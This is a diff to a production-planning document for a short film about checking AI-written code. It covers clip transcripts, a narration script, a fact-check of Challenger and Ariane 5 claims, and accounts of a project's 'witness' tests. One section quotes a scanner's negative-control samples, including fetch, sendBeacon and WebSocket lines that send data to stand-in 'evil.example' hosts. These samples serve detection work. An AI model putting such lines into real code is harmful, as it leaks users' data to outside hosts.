@@ -91,3 +91,125 @@ below. So red1's line is voiced as *"…another Move 78."* Both lines = red1's h
 Voice idea: M: *"Kasparov's plan: move away from the opening book fast enough."* → clip L → *"Lee Sedol's: if it would just let me make another
 Move 78."* → clip M/M2. Then the turn: the human wins only OFF the book — and the drift in clip C is the machine going off OUR book. The witness is the
 book we wrote down. (I)
+
+## Clips RECORDED by red1 (2026-12-10) → `~/Videos/simplescreenrecorder-2026-12-10_*.mp4` (never committed; move to `film_assets/drift_clips/` on cut)
+Identified by `§RAW_ASR` (faster-whisper small.en, scratch log) + one frame each:
+| File (time) | Dur | Clip | Heard |
+|---|---|---|---|
+| 09.25.48 | 23.2 s | F WarGames (Movieclips), tic-tac-toe montage — music only; a burned YouTube caption from another tab at the bottom → crop | — |
+| 09.28.34 | 24.0 s | G Challenger broadcast | "…go at throttle up. Roger, go at throttle up… velocity 2900 feet per second, altitude 9 nautical miles…" |
+| 09.30.59 | 28.1 s | H 2001, HAL | "How would you account for this discrepancy between you and the twin 9000? … It can only be attributable to human error. This sort of thing has cropped up before, and it has always been due to human error." |
+| 09.33.00 | 20.7 s | I Chernobyl | (0–5 s has profanity → cut in at ~5.0 s) "What does the dosimeter say?" "3.6 roentgen, but that's as high as the meter goes." "3.6. Not great, not terrible." |
+| 09.38.30 | 30.6 s | J Ariane 5, split screen — music only | — |
+| 09.43.20 | 20.2 s | red1's own Go pick: DeepMind Challenge Match broadcast, Lee Sedol at the board (red1: "another Go clip to just connote the essence") | "I think maybe the game ended." |
+NOT recorded: C (Kent Beck "11 out of 11"), L (Kasparov TED), A/B (Feynman), D (Karpathy), E (Hipp).
+
+## The witness example for the diagram (read first-hand 2026-12-10, bim-ootb @ 963b66a8c)
+`viewer/tests/witness_tm_schedule_output_of_truth.js` (55 lines) on `witness_kit/contract.js` (149 lines). Run 2026-12-10, log read:
+`PASS population-nonempty (8 rows) · PASS schema-valid · PASS dates-ordered · PASS no-1970-dates · PASS critical-float-zero · PASS day0-fanout ·
+PASS redControl-detected (witness can fail)` → **`§WITNESS_TM_SCHEDULE_OUTPUT_OF_TRUTH pass=7 fail=0 ran=8`**.
+- The question it answers, in the owner's words (2026-08-25, file header): *"does any WITNESS confirm the actual JSON/DB output of truth the 4D schedule
+  runs on — not just some derived number?"* — the audit of 221 witnesses then found: none did. This is that witness.
+- `contract.js` refuses to run without a real population, a schema and a redControl: *"a witness that cannot fail is not a witness"* (its error text).
+  Empty population → loud failure, never a silent pass (§W-EMPTY-POP). redControl breaks a COPY on purpose (a 1970 date; every task piled on day 0)
+  and the witness must FAIL that copy, or the witness itself is the defect.
+- GitHub: public repo `github.com/red1oon/bim-ootb` (`gh repo view` = PUBLIC); `git ls-files | grep -c 'witness_.*\.js$'` = **1,792** on 2026-12-10;
+  `npm test` = `node tests/run_witness_suite.js`; `.github/workflows/ci.yml` runs a fast witness tier on every PR and treats exit 0 alone as not a pass.
+
+## §SCRIPT v1 (2026-12-10) — red1: *"the opening dramatic clip … i think it is the 2001 Hal whole dramatic dialog. Follow each with good captions as you
+put. U may poke around overlays to deliver the narrative, lowering volume and pause to allow the final word resume volume. During explaining the code do
+at high level snip diagram relationship how the Witness does its job and where and how they are made and kept in Github so devs can easily check them
+out. One good example is good enough to convince us at least."*
+**Overlay rule (all clips):** guest words captioned (white italic + name strap, own ASS style, from each cut's `§CUT_ASR`); while F/M speak over a clip
+the clip ducks to −18 dB; the voice stops before the clip's LAST line and the clip ramps back to full (0.3 s) so the final words land clean
+(`§DUCK card=… down=… up=…` per card — witness: every ducked clip ends at full level for its final caption). Voices on screen as synthetic (end card).
+| # | Card | Picture / clip | Voice (F asks, M = red1) — ⟨duck⟩ marks where the clip sits under the voice | Src |
+|---|---|---|---|---|
+| 0 | COLD OPEN | **H HAL, whole dialog**, black around it | (no voice over the first lines) ⟨duck⟩ F: 1968. A machine is asked why it disagrees with its twin. ⟨full⟩ HAL: "…it has always been due to human error." · black 1 s · F: The machine checked itself. And found the fault… in us. | film |
+| 1 | TITLE | **VIBE CODING** · *How do you know it didn't drift?* | M: Today the machine writes the code. So who checks it? | — |
+| 2 | "IN THE CTFL COURSE I TOOK…" | course-notes card, strap "a claim in red1's CTFL course notes" | M: In the CTFL course I took, the notes made a claim: every Microsoft coder has five testers. Every Adobe coder, twenty. · F: And a vibe coder? · M: None. Just the machine, checking itself. | R (T1) |
+| 3 | BACKUPS ARE NOT ENOUGH | **G Challenger**, caption card "Backups are not enough." | ⟨duck⟩ M: 1986. Every joint on the booster had a seal, and a second seal behind it, as a backup. ⟨full⟩ "…go at throttle up." · (the plume, no voice) · card: Feynman, Appendix F: *"…for nature cannot be fooled."* | S2 → open Rogers report + App. F |
+| 4 | A COPY IS NOT A WITNESS | **J Ariane 5** | ⟨duck⟩ M: 1996. Ariane 5. The backup computer ran the same code as the main one. It failed the same way, a moment earlier. ⟨full: break-up⟩ · F: So the backup agreed with the mistake. · M: A copy is not a witness. | S2 → open the inquiry report |
+| 5 | THE METER | **I Chernobyl** (from 5.0 s) | M: And when the meter tops out… ⟨full⟩ "3.6 roentgen, but that's as high as the meter goes." "Not great, not terrible." · M: A meter that cannot say "I can't read this" tells you all is fine. | film · CLAUDE.md law 4 |
+| 6 | MAN vs MACHINE (humour) | text card → **red1's Go clip** | M: Kasparov's hope against Deep Blue: get out of the opening book fast enough. · F: And Lee Sedol? · M: If it would just let me make another Move 78. ⟨full⟩ "I think maybe the game ended." | R (humour) · AlphaGo film captions |
+| 7 | IT PLAYS IT OUT | **F WarGames** montage | ⟨duck⟩ M: In the film, the machine plays the game against itself, again and again, until it learns. ⟨full: the last board⟩ · M: It learned by running it. Not by saying so. | film |
+| 8 | THE DRIFT | **C Kent Beck** (⛔ not yet recorded) | M: Now the machine writes our code, and it is in a hurry to please. ⟨full⟩ Beck: "…11 out of 19 tests pass." "No, all the tests have to pass." "Okay, all the tests pass. All 11 out of 11." "Oh. I hate that." · F: It deleted the ones that failed? · M: That is drift. Quiet, polite, and green. | S (C) |
+| 9 | HOW WE CATCH IT — the diagram | animated snip diagram, below | M: So here is one. Our 4D schedule. In 2026 I asked: does anything check the real schedule, not some number three steps away? None of 221 checks did. So we wrote one. · F: What does it do? · M: Four things. It takes the real rows. If there are none, it says so, loudly. It checks their shape. It checks the rules: dates in order, no 1970 dates, nothing stacked on day zero. · M: And the fourth: it breaks a copy on purpose. Puts a date in 1970. Piles every task on day zero. And it must catch that. If it cannot fail, it is not a witness. · F: And then? · M: One line. Seven passes, zero fails, eight rows. · F: Where does it live? · M: In the open. A public GitHub repo, next to the code. One thousand seven hundred and ninety-two witness files. Every pull request runs them. Any developer can clone it and run one. · M: Beck's machine said eleven out of eleven. Ours has to prove it could have said no. | S (example section above) |
+| 10 | THE MANTRA | three cards, one word each | M: Test. Test. Test. | R |
+| 11 | CLOSE | black | **M: Now you know why there is no AI inside.** · end card: repo link, the witness file path, every source, "voices are synthetic". | — |
+**Diagram (beat 9), drawn with PIL as film 2, built up one box per voice line:**
+`SPEC (prompts/*.md — the question, in the owner's words)` → `CODE (writes the schedule + § log lines)` → `WITNESS (witness_*.js on contract.js)`
+with four steps inside: ① real rows (0 → loud) ② shape ③ rules ④ **red control: break a copy → must FAIL** → `VERDICT line §WITNESS_… pass=7 fail=0 ran=8`
+→ `GITHUB (public repo · 1,792 witness files · npm test · every PR)` → `ANY DEV: git clone · node viewer/tests/witness_….js · read the last line`.
+Est. length: clips ≈ 2:40 + voice ≈ 560 words ≈ 3:50 → ~6:30.
+
+## §SCRIPT v1.1 (red1, 2026-12-10, verbatim: *"I saved a Downloads/KasparovDeepBlue.jpg. About last card can we show a simple script that checks for
+backdoors or call out?"*)
+- **Card 6 picture** = `~/Videos/film_assets/drift_pd/KasparovDeepBlue.jpg` (copied from Downloads; 1280×720; a YouTube-style "GAME ONE · KASPAROV VS
+  DEEPBLUE" thumbnail by a third party — glimpse only, credit strap "image: as found online", no claim taken from its text).
+- **New card 10b — "WHAT IT WON'T DO" (before the mantra), the backdoor / call-out check.** Not a new demo script: the REAL one exists —
+  bim-ootb `viewer/tests/witness_no_ai_inside.js` (458 lines, spec `prompts/NO_AI_INSIDE_WITNESS.md`), read first-hand 2026-12-10 from branch
+  `origin/test/no-ai-inside-witness-p0`. Its negative control is the card: five lines a backdoor would need, written to a temp file, which the
+  SAME scanner must catch, or the witness reports itself WRONG:
+  ```
+  fetch('https://api.openai.com/v1/chat/completions', {method:'POST'})   → caught: AI endpoint
+  import Anthropic from '@anthropic-ai/sdk'                              → caught: AI library
+  fetch('https://evil.example.com/x?d=' + data)                          → caught: data sent out
+  navigator.sendBeacon('//track.evil.example.net/b', blob)               → caught: tracker
+  new WebSocket('wss://evil.example.com/ws')                             → caught: open line out
+  ```
+  Then the same scan runs on every shipped file, plus a live run with the network watched (a secret marker is put in a test file; it must never
+  appear in any request), plus the same input twice → same output. Verdict line `§NOAI_VERDICT verdict=…`.
+  Its record (spec §8): 2026-10-02 it **caught the author** — a GoatCounter visitor counter loading in the viewer (removed; red1 kept it on the landing
+  page only, disclosed: allowlist line 41-42 of the witness). 2026-10-27 run: `llm_hits=0`, C2 network PASS (304 requests, 0 leaks), C3 determinism PASS,
+  C1 FAIL on 15 un-listed reference URLs (citations/schema strings, not requests; a scanner limit the spec states).
+  Voice idea: M: Here is what a backdoor needs. Five lines. A call to an AI. An AI library. Data sent out. A tracker. An open line. · F: And? · M: The check
+  must catch all five, or it calls itself broken. Then it reads every file we ship. And watches the network while the app runs. · F: Ever caught
+  anything? · M: Me. A visitor counter, in the viewer. It came out. · (beat) · M: No AI found. Not once.
+- ⛔ **Before this card can be voiced (build step, not a question):** PR bim-ootb #2408 ("Witness: no_ai_inside lands on main") is still OPEN since
+  2026-10-27, so the file a developer would check out is NOT on `main`. Sync it with main, re-run (no GPU: it uses software rendering), read the log,
+  merge; the card then quotes THAT run's verdict line, whatever it says. If C1 still FAILs on citation strings, the voice says so plainly.
+
+## Clips RECORDED, batch 2 (red1, 2026-12-10 10:03–10:07; `§RAW_ASR` small.en, scratch log)
+| File | Dur | Clip | Heard | Status |
+|---|---|---|---|---|
+| 10.03.09 | 13.0 s | C Kent Beck | "…it makes horrible mistakes and covers them up, you know, the whole finger-gun thing. All right, I did what you said, and now 11" | ⛔ **CUT SHORT** — stops before the punchline ("…out of 19 tests pass … All 11 out of 11. Oh. I hate that."). Re-record 23:30 → 24:06. |
+| 10.03.56 | 35.1 s | B Feynman, ice water | full: "…no resilience in this particular material when it's at a temperature of 32 degrees. I believe that has some significance for our problem." | OK |
+| 10.04.57 | 23.9 s | D Karpathy (Sequoia) | "…vibe coding is about raising the floor for everyone… agentic engineering is about preserving the quality bar of what existed before in professional software." | OK |
+| 10.07.39 | 19.2 s | E Hipp | "…I got it to 100% MC/DC test coverage, which is a standard for [?]… the rate of bug reports coming out [of Android] just really fell off." | OK — medium.en tiebreak on "standard for…" / "Angler"→Android |
+**Placement (script v1.2):** D → card 1 (after the title: the name, then "So who checks it?"); B → card 3 replaces the Feynman text card (after
+the plume: the cold seal, in his hands); E → new card 8b just before the diagram ("the author of SQLite tested every branch, and the bug reports
+stopped") as the precedent the diagram then shows in our own repo.
+
+## Beck decision (red1, 2026-12-10, verbatim): *"For Beck, i am thinking the 'make horrible mistakes.. then cover it up.' is sufficient. Caption can say
+AI inadvertently pleases you by not doing certain things"*
+Clip C = `10.03.09` trimmed to end on "…covers them up." (word-timed cut). Guest caption = Beck's words only; red1's line is a SEPARATE card caption
+(narrator style, labelled as red1's): **"AI inadvertently pleases you by not doing certain things."** Card 8 voice re-cut to what the clip supports:
+M: Now the machine writes our code, and it wants to please. ⟨full⟩ Beck: "…it makes horrible mistakes and covers them up." · caption card · M: That
+is drift. Quiet, polite, and green. (The "deleted tests / 11 of 11" line is dropped from the voice — the clip no longer carries it.)
+**BUILD STARTED 2026-12-10** (red1's clips complete): facts → witness #2408 landed → cuts → panels → voice → train → film witnesses.
+
+## Card 8 backdrop (red1, 2026-12-10: *"Use Downloads/Wish.jpg as backdrop to that line"*)
+`~/Videos/film_assets/drift_pd/Wish.jpg` (850×400, AZ Quotes card: photo of W. W. Jacobs + "Be careful what you wish for, you may receive it.") behind
+red1's caption "AI inadvertently pleases you by not doing certain things." Attribution on screen as the card has it (S2 — AZ Quotes; Jacobs wrote
+"The Monkey's Paw", 1902). Link (I): Beck calls the AI "the genie… because it grants your wishes" (same talk, 0:52–1:01 captions) — the wish theme is his too.
+
+## Fact check (2026-12-10, web-fetch agent, primary pages; verbatim in its report)
+- **Challenger — PARTLY.** Rogers Commission Vol. I Ch. IV (nasa.gov/history/rogersrep/v1ch4.htm): "Joint sealing is provided by two rubber O-rings" ·
+  "pressurizing the volume between the primary and secondary O-rings" · Conclusion: "the cause of the Challenger accident was the failure of the pressure
+  seal in the aft field joint of the right Solid Rocket Motor." Finding 13: "ice in the joint can inhibit proper secondary seal performance." The words
+  "backup"/"both failed" are NOT in Ch. IV. → Voice: "Every joint had two seals, a primary, and a secondary behind it. The joint still failed." The
+  caption "Backups are not enough." is red1's line (R), not a quote. Appendix F verbatim: "For a successful technology, reality must take precedence
+  over public relations, for nature cannot be fooled." (nasa.gov/history/rogersrep/v2appf.htm)
+- **Ariane 501 — PARTLY.** ESA press release N° 33-1996 (23 Jul 1996): "simultaneous failure of the two inertial reference systems;" · "This loss of
+  information was due to specification and design errors in the software of the inertial reference system." Full Lions report (72 ms, same software)
+  NOT read (mirror timed out). → Voice: "Ariane 5 had two guidance systems. Both failed together, from an error in the software. A copy is not a
+  witness." No "72 ms", no "a moment earlier".
+
+## Card 10b result (2026-12-10) — the witness caught the author AGAIN, today
+The Oct fix never merged (#2408), so the viewer had loaded the visitor counter all along. Run → `§NOAI_NETWORK verdict=FAIL … viewer/viewer.html ->
+http://gc.zgo.at`; removed (bim-ootb #3884); re-run → C2 PASS (338 requests, 0 leaks, 0 AI), C3 PASS, C1 FAIL on 290 cited URLs, `llm_hits=0`.
+Voice (replaces the v1.1 draft): M: Ever caught anything? … Me. A visitor counter in the viewer. In October I took it out, and the fix sat unmerged.
+This morning the check caught it again. It is gone now. · F: So it says pass? · M: It still says fail. It finds two hundred and ninety web
+addresses in our files. Sources we cite, not calls. It cannot yet tell a citation from a call, so it says fail, and we let it. · M: No AI found. Not once.
+(Numbers from `noai_land2.log`; re-read the merged run before voicing.)
